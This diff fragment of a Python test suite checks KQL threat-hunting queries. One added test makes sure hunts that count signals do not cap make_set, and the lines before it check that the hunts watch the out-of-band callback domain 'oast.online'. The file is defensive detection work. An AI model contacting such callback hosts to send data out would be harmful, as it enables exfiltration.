+        self.assertIn("oast.online", sent)
+        self.assertEqual(sent - watched, set())
 
 
 class TwinRegexTests(unittest.TestCase):
@@ -2258,6 +2700,20 @@ class KqlShapeTests(unittest.TestCase):
         for uid, body in kql_units():
             self.assertNotRegex(body, r"dcount\(\s*TenantId\s*\)", uid)
             self.assertNotRegex(body, r"\bby\b[^|\n]*\bTenantId\b", uid)
+
+    def test_a_set_whose_length_is_counted_is_not_capped(self):
+        # H-AGT-089 shipped make_set(Signal, 4) over five signals and H-AGT-039 make_set(Signal, 10)
+        # over thirteen, and each then counted or sorted by array_length(Signals): the count
+        # stopped at the cap. Found by review on 2026-12-12; six more hunts had a cap that
+        # happened to fit, until the next signal is added.
+        counted = set()
+        for uid, body in kql_units():
+            if "array_length(Signals)" in body and "make_set(Signal" in body:
+                self.assertNotRegex(body, r"Signals = make_set\(Signal\s*,", uid)
+                self.assertIn("Signals = make_set(Signal)", body, uid)
+                counted.add(uid)
+        self.assertEqual(counted, {"H-AGT-014", "H-AGT-039", "H-AGT-054", "H-AGT-068", "H-AGT-070", "H-AGT-084", "H-AGT-086",
+                                   "H-AGT-089"})
 
     def test_a_comparison_is_not_cast_to_a_number(self):
         for uid, body in kql_units():
